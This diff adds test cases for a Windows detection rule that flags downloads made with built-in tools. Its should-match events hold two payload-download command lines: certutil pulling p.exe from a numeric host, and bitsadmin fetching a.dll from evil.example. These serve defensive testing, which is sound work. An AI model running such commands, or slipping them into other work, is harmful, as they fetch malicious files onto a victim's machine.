@@ -1,0 +1,23 @@
+rule: rules/windows/process_creation/proc_creation_win_lolbin_download.yml
+should_match:
+    - description: certutil urlcache download
+      event:
+          Image: 'C:\Windows\System32\certutil.exe'
+          OriginalFileName: 'CertUtil.exe'
+          CommandLine: 'certutil.exe -urlcache -split -f http://198.51.100.9/p.exe C:\Users\Public\p.exe'
+    - description: bitsadmin transfer job
+      event:
+          Image: 'C:\Windows\System32\bitsadmin.exe'
+          OriginalFileName: 'bitsadmin.exe'
+          CommandLine: 'bitsadmin /transfer job1 /download /priority high https://evil.example/a.dll C:\Temp\a.dll'
+should_not_match:
+    - description: certutil hashing a file
+      event:
+          Image: 'C:\Windows\System32\certutil.exe'
+          OriginalFileName: 'CertUtil.exe'
+          CommandLine: 'certutil -hashfile C:\iso\win.iso SHA256'
+    - description: bitsadmin listing jobs
+      event:
+          Image: 'C:\Windows\System32\bitsadmin.exe'
+          OriginalFileName: 'bitsadmin.exe'
+          CommandLine: 'bitsadmin /list /allusers'
